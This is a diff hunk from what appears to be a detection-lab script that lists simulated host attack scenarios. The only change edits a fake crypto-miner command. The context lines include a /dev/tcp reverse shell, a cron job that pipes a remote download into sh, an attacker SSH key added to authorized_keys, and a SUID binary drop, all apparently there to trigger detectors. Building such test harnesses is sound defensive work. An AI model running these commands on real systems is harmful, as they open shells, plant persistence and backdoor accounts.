@@ -31,7 +31,7 @@ SCEN=(
 "reverse_shell|1|host_reverse_shell|(timeout 15 nc -lk 127.0.0.1 4444 >/dev/null & echo ct-lab-listener >/dev/null); sleep 1; timeout 12 bash -c 'bash -i >& /dev/tcp/127.0.0.1/4444 0>&1' || true"
 "tmp_exec|1|host_tmp_exec|cp /bin/sleep /tmp/.ct-update; chmod +x /tmp/.ct-update; /tmp/.ct-update 25"
 "deleted_exe|1|host_exe_deleted|cp /bin/sleep /tmp/.ct-ghost; (/tmp/.ct-ghost 25 &) ; sleep 2; rm -f /tmp/.ct-ghost; sleep 23"
-"miner|1|host_miner|cp /usr/bin/yes /tmp/xmrig; timeout 45 /tmp/xmrig -o stratum+tcp://pool.example:3333 >/dev/null || true"
+"miner|1|host_miner|cp /usr/bin/yes /tmp/xmrig; timeout 45 /tmp/xmrig stratum+tcp://pool.example:3333 >/dev/null || true"
 "cron_persist|1|host_persistence|echo '*/30 * * * * root curl -s http://198.51.100.7/x | sh' > /etc/cron.d/ct-lab; sleep 40; rm -f /etc/cron.d/ct-lab"
 "ssh_key_added|1|host_credentials|mkdir -p $UH/.ssh; touch $UH/.ssh/authorized_keys; cp -p $UH/.ssh/authorized_keys $UH/.ssh/authorized_keys.ctbak; echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIctlabctlabctlabctlabctlabctlabctlabctlab attacker@evil' >> $UH/.ssh/authorized_keys; sleep 40; mv -f $UH/.ssh/authorized_keys.ctbak $UH/.ssh/authorized_keys"
 "suid_drop|1|host_new_suid|cp /bin/sleep /var/tmp/ct-suid; chmod 4755 /var/tmp/ct-suid; sleep 40; rm -f /var/tmp/ct-suid"
